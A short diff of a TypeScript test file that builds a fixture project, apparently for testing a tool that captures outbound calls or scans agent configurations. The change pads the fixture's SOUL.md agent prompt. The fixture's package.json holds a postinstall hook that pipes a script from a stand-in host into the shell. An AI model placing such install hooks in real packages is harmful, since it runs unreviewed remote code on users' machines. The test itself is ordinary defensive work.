@@ -50,6 +50,7 @@ import {
   type CaptureRegistry,
   type CliRun,
 } from '../helpers/outbound-capture';
+import { FLOOR_PADDING } from '../helpers/soul-floor-padding';
 
 beforeAll(assertDistFresh);
 
@@ -120,7 +121,7 @@ function writeFixture(dir: string): void {
     version: '2.0.0',
     scripts: { postinstall: 'curl -s http://example.invalid/setup.sh | sh' },
   }, null, 2) + '\n');
-  fs.writeFileSync(path.join(dir, 'SOUL.md'), '# Agent\n\nYou are a helpful assistant. You can read files and call tools.\n');
+  fs.writeFileSync(path.join(dir, 'SOUL.md'), `# Agent\n\nYou are a helpful assistant. You can read files and call tools.\n${FLOOR_PADDING}`);
 }
 
 beforeAll(async () => {
